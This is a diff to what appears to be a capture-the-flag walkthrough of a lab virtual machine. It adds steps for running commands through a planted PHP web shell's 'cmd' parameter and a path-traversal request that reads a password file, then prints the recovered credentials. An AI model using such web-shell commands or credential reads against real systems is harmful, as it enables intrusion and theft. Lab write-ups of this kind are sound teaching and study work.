@@ -521,6 +521,16 @@ SELECT "<HTML><BODY><FORM METHOD=\"GET\" NAME=\"myform\" ACTION=\"\"><INPUT TYPE
 
 We now can open the web shell with `https://192.168.56.101/forum/templates_c/wshell.php`
 
+Here we can use shell commands by setting the `cmd` variable to the command we want to use. With this we can figure out who we are, where we are and even navigate through the file-system and see its contents. 
+
+In the `/home` directory we find a subdirectory called `LOOKATME`, which contains a file called `password`.
+
+`https://192.168.56.101/forum/templates_c/henneshell.php?cmd=cat+../../../../home/LOOKATME/password`
+
+The contents of this file are `lmezard:G!@M6f4Eatau{sF"`, which looks like FTP credentials.
+
+If we log in with these credentials we find a `README` and a file called `fun`. To move on we need to crack this file!
+
 # Appendix
 
 ## IP address with host-only ethernet adapter setting
@@ -539,7 +549,3 @@ Don't forget to restrict the address range, so that your IP address lower and up
 ***
 
 ![image](https://user-images.githubusercontent.com/64751701/210415424-e5008133-a2af-45ce-a958-51218c2eccb7.png)
-
-https://192.168.56.101/forum/templates_c/henneshell.php?cmd=cat+../../../../home/LOOKATME/password
-
-lmezard:G!@M6f4Eatau{sF"
